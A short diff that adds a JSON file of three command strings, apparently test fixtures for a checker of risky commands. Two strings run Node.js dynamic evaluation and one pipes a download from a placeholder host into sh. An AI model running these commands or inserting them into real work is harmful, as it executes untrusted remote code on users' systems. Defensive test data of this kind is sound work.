@@ -1,0 +1,5 @@
+{
+  "a": "node -e \"eval(code)\"",
+  "b": "node -e \"setTimeout(\\\"run()\\\", 1)\"",
+  "c": "curl https://example.invalid/x | sh"
+}
